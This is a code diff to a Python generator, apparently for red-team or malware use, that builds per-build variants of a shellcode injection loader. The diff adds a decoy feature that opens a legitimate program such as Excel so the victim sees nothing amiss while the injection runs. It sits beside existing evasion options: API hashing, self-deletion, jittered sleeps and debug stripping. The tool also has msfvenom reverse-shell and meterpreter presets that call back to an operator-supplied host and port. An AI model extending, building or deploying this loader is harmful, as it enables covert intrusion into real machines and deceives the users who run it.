@@ -48,7 +48,7 @@ BANNER = r"""__        __   _ _   _ ___ ____  ___ ____  _____
 
 EPILOG = """\
 flag groups:
-  behavior   --encrypt, --name, --out, --build, --selftest
+  behavior   --encrypt, --name, --out, --build, --selftest, --decoy, --preset, --lhost, --lport
   heuristic  --sleep, --self-delete, --strip-dbg
   static     --randomize-hash-tokens, --no-rwx-reuse, --no-hardened-children, --slot
 
@@ -258,6 +258,42 @@ static VOID SelfDeleteExecutable()
 
 """
 
+DECOY_FN = """\
+//
+// whispergen: red-herring module - visibly open a decoy program before the
+// injection choreography starts. ShellExecuteW resolves App Paths exactly like
+// the Run dialog, so a bare "excel.exe" opens the real Excel; it runs as a
+// normal, separate process - nothing is injected into it. A missing decoy is
+// logged and ignored: it must never abort the run.
+//
+static VOID LaunchDecoyProgram()
+{
+    HMODULE         hShell32       = NULL;
+    fnShellExecuteW pShellExecuteW = NULL;
+
+    hShell32 = g_WinAPIs.pLoadLibraryA("shell32.dll");
+    if (!hShell32)
+    {
+        DBG("[!] Decoy: LoadLibraryA(shell32.dll) Failed");
+        return;
+    }
+
+    pShellExecuteW = (fnShellExecuteW)GetProcAddressH(hShell32, CRC32B_SHELLEXECUTEW);
+    if (!pShellExecuteW)
+    {
+        DBG("[!] Decoy: GetProcAddressH(ShellExecuteW) Failed");
+        return;
+    }
+
+    if ((ULONG_PTR)pShellExecuteW(NULL, L"open", DECOY_PROGRAM, NULL, NULL, SW_SHOWNORMAL) > 32)
+        DBG("[+] Decoy: Launched %ws", DECOY_PROGRAM);
+    else
+        DBG("[!] Decoy: ShellExecuteW Failed (Error: %lu)", GetLastError());
+}
+
+
+"""
+
 BUILD_PS1 = r"""# whispergen build script (generated) - run on Windows with Visual Studio 2022.
 $ErrorActionPreference = "Stop"
 $vswhere = Join-Path ${env:ProgramFiles(x86)} "Microsoft Visual Studio\Installer\vswhere.exe"
@@ -306,6 +342,14 @@ def hash_define(api_name, value):
     name = f"CRC32B_{to_token(api_name)}"
     return f"#define {name:<48}0x{value:08X}"
 
+def decoy_program(program):
+    """Validate + normalize a --decoy program; returns (program, C wide-string literal)."""
+    if not program or program != program.strip() or any(ord(c) <= 31 or ord(c) > 126 for c in program):
+        raise ValueError("must be non-empty printable ASCII, no newlines, no leading/trailing whitespace")
+    if "/" not in program and "\\" not in program and "." not in program:
+        program += ".exe"  # bare name: App Paths resolves it the way Win+R does
+    return program, 'L"' + program.replace("\\", "\\\\").replace('"', '\\"') + '"'
+
 
 # Upstream Maldev-Academy/WhisperLoader commit the vendored template was pinned at.
 # Used when the template ships without .git (as in this repo); a live checkout reports its own HEAD.
@@ -330,11 +374,15 @@ def template_commit():
 PRESET_USED = (None, None, None)
 
 
-def generate(payload, name, out, encrypt="xor", sleep_ms=0, self_delete=False,
+def generate(payload, name, out, encrypt="xor", sleep_ms=0, self_delete=False, decoy=None,
              strip_dbg=False, randomize_tokens=False, no_rwx_reuse=False,
              no_hardened_children=False, slot="peb-spare", toolset="v145"):
     """Create a per-build WhisperLoader variant at `out`. Returns the build manifest dict."""
     out = Path(out)
+
+    decoy_c = None
+    if decoy is not None:  # "" must fail validation, not silently disable the decoy
+        decoy, decoy_c = decoy_program(decoy)  # validate + C literal, before any file is written
     timestamp = datetime.now(timezone.utc)
     ts_compact = timestamp.strftime("%Y-%m-%d %H:%M:%SZ")
 
@@ -404,6 +452,9 @@ def generate(payload, name, out, encrypt="xor", sleep_ms=0, self_delete=False,
                        "#define PAYLOAD_PLAIN_SIZE (sizeof(x64CmdShellcode) - PAYLOAD_NONCE_SIZE)\n\n")
     if sleep_ms > 0:
         cfg_insert += f"#define PRE_INJECT_SLEEP_MS {sleep_ms}\n\n"
+
+    if decoy:
+        cfg_insert += f"#define DECOY_PROGRAM {decoy_c}\n\n"
     if no_rwx_reuse:
         main_c = sub(main_c, "#define REUSE_RWX_REGIONS           TRUE",
                      "#define REUSE_RWX_REGIONS           FALSE", "REUSE_RWX_REGIONS toggle")
@@ -471,12 +522,16 @@ def generate(payload, name, out, encrypt="xor", sleep_ms=0, self_delete=False,
     if self_delete:
         resolves += (f"    RESOLVE_IMPORT(hKernel32Module, {'pCreateFileW,':<31}CRC32B_{to_token('CreateFileW')});\n"
                      f"    RESOLVE_IMPORT(hKernel32Module, {'pGetModuleFileNameW,':<31}CRC32B_{to_token('GetModuleFileNameW')});\n")
+    if decoy:
+        resolves += f"    RESOLVE_IMPORT(hKernel32Module, {'pLoadLibraryA,':<31}CRC32B_{to_token('LoadLibraryA')});\n"
     if resolves:
         anchor = "    RESOLVE_IMPORT(hKernel32Module, pGetThreadDescription,         CRC32B_GETTHREADDESCRIPTION);\n"
         main_c = sub(main_c, anchor, anchor + resolves, "RESOLVE_IMPORT kernel32 anchor")
 
-    # Grandparent first statements: self-delete, then sleep+jitter.
+    # Grandparent first statements: decoy first, then self-delete, then sleep+jitter.
     gp_pre = ""
+    if decoy:
+        gp_pre += "    LaunchDecoyProgram();\n"
     if self_delete:
         gp_pre += "    SelfDeleteExecutable();\n"
     if sleep_ms > 0:
@@ -495,6 +550,11 @@ def generate(payload, name, out, encrypt="xor", sleep_ms=0, self_delete=False,
         main_c = sub(main_c, "static int GrandparentMain(IN LPCWSTR pwszSelfNtPath, IN LPCWSTR pwszSelfWin32Path)",
                      SELF_DELETE_FN + "static int GrandparentMain(IN LPCWSTR pwszSelfNtPath, IN LPCWSTR pwszSelfWin32Path)",
                      "SelfDeleteExecutable placement")
+
+    if decoy:
+        main_c = sub(main_c, "static int GrandparentMain(IN LPCWSTR pwszSelfNtPath, IN LPCWSTR pwszSelfWin32Path)",
+                     DECOY_FN + "static int GrandparentMain(IN LPCWSTR pwszSelfNtPath, IN LPCWSTR pwszSelfWin32Path)",
+                     "LaunchDecoyProgram placement")
 
     write_text(main_c_path, main_c)
 
@@ -530,6 +590,22 @@ def generate(payload, name, out, encrypt="xor", sleep_ms=0, self_delete=False,
                      ");\n\n")
         fields += (f"    {'fnCreateFileW':<35} pCreateFileW;\n"
                    f"    {'fnGetModuleFileNameW':<35} pGetModuleFileNameW;\n")
+
+    if decoy:
+        defines += (hash_define("LoadLibraryA", crc32b(b"LoadLibraryA", fold_case=False)) + "\n"
+                    + hash_define("ShellExecuteW", crc32b(b"ShellExecuteW", fold_case=False)) + "\n")
+        typedefs += ("typedef HMODULE (WINAPI *fnLoadLibraryA)(\n"
+                     "    IN LPCSTR                   lpLibFileName\n"
+                     ");\n\n"
+                     "typedef HINSTANCE (WINAPI *fnShellExecuteW)(\n"
+                     "    IN HWND                     hwnd,\n"
+                     "    IN LPCWSTR                  lpOperation,\n"
+                     "    IN LPCWSTR                  lpFile,\n"
+                     "    IN LPCWSTR                  lpParameters,\n"
+                     "    IN LPCWSTR                  lpDirectory,\n"
+                     "    IN INT                      nShowCmd\n"
+                     ");\n\n")
+        fields += f"    {'fnLoadLibraryA':<35} pLoadLibraryA;\n"
 
     if defines:
         anchor = hash_define("TpReleaseJobNotification", 0x26F75542) + "\n"
@@ -599,6 +675,7 @@ def generate(payload, name, out, encrypt="xor", sleep_ms=0, self_delete=False,
         "flags": {
             "sleep_ms": sleep_ms,
             "self_delete": self_delete,
+            "decoy": decoy,
             "strip_dbg": strip_dbg,
             "randomize_hash_tokens": randomize_tokens,
             "no_rwx_reuse": no_rwx_reuse,
@@ -643,8 +720,8 @@ def selftest():
                 pbin.write_bytes(payload)
                 out = td / "out"
                 manifest = generate(payload, f"Selftest-{cipher}", out, encrypt=cipher,
-                                    sleep_ms=2500, self_delete=True, strip_dbg=True,
-                                    randomize_tokens=True)
+                                    sleep_ms=2500, self_delete=True, decoy="excel.exe",
+                                    strip_dbg=True, randomize_tokens=True)
 
                 inner = out / manifest["name"]
                 main_c = read_text(inner / "Main.c")
@@ -685,6 +762,10 @@ def selftest():
 
                 # modules actually wired
                 assert "SelfDeleteExecutable();" in main_c and "PRE_INJECT_SLEEP_MS 2500" in main_c
+                assert "LaunchDecoyProgram();" in main_c and '#define DECOY_PROGRAM L"excel.exe"' in main_c
+                assert main_c.index("LaunchDecoyProgram();") < main_c.index("SelfDeleteExecutable();"), \
+                    "decoy must run before self-delete/sleep so the decoy opens immediately"
+                assert "SHELLEXECUTEW" in main_c and "SHELLEXECUTEW" in read_text(inner / "Common.h")
                 checks.append(cipher)
         print(f"selftest: PASS ({', '.join(checks)})")
         return 0
@@ -747,6 +828,10 @@ def parse_args(argv=None):
                     help="pre-inject sleep with rdtsc jitter, 0=off (default: 0)")
     ap.add_argument("--self-delete", action="store_true",
                     help="delete the executable on run (FILE_FLAG_DELETE_ON_CLOSE)")
+    ap.add_argument("--decoy", default=None, metavar="PROGRAM",
+                    help="decoy program to visibly open on run, as a normal separate process: "
+                         "any name the Run dialog accepts (e.g. excel, winver, notepad) "
+                         "or a full path - quote it if it contains spaces")
     ap.add_argument("--strip-dbg", action="store_true",
                     help="force-strip DBG output from Release builds")
     ap.add_argument("--randomize-hash-tokens", action="store_true",
@@ -759,9 +844,9 @@ def parse_args(argv=None):
                     help="APC scratch slot option (default: peb-spare)")
     ap.add_argument("--toolset", default="v145", metavar="VER",
                     help="MSVC platform toolset for the generated project: v143 = VS2022, v145 = VS2026 (default: v145)")
-    ap.add_argument("--preset", choices=sorted(PRESETS), metavar="NAME", default=None,
-                    help=f"generate the payload with msfvenom instead of reading a file: {', '.join(sorted(PRESETS))}"
-                         " (reverse presets need --lhost/--lport)")
+    ap.add_argument("--preset", choices=sorted(PRESETS), default=None,
+                    help="render the payload via msfvenom instead of reading a PAYLOAD file "
+                         "(reverse presets need --lhost/--lport)")
     ap.add_argument("--lhost", default=None, metavar="IP",
                     help="callback address for reverse presets (required with --preset shell_reverse_tcp / meterpreter_reverse_tcp)")
     ap.add_argument("--lport", type=int, default=4444, metavar="PORT",
@@ -803,13 +888,17 @@ def main(argv=None):
         print(f"[!] output directory already exists: {out}")
         return 1
 
-    manifest = generate(
-        payload, args.name, out,
-        encrypt=args.encrypt, sleep_ms=args.sleep, self_delete=args.self_delete,
-        strip_dbg=args.strip_dbg, randomize_tokens=args.randomize_hash_tokens,
-        no_rwx_reuse=args.no_rwx_reuse, no_hardened_children=args.no_hardened_children,
-        slot=args.slot, toolset=args.toolset,
-    )
+    try:
+        manifest = generate(
+            payload, args.name, out,
+            encrypt=args.encrypt, sleep_ms=args.sleep, self_delete=args.self_delete,
+            decoy=args.decoy,
+            strip_dbg=args.strip_dbg, randomize_tokens=args.randomize_hash_tokens,
+            no_rwx_reuse=args.no_rwx_reuse, no_hardened_children=args.no_hardened_children,
+            slot=args.slot, toolset=args.toolset,
+        )
+    except ValueError as e:
+        ap.error(str(e))
 
     print(f"[+] Generated '{manifest['name']}' in {out}")
     print(f"    cipher : {manifest['encrypt']}")
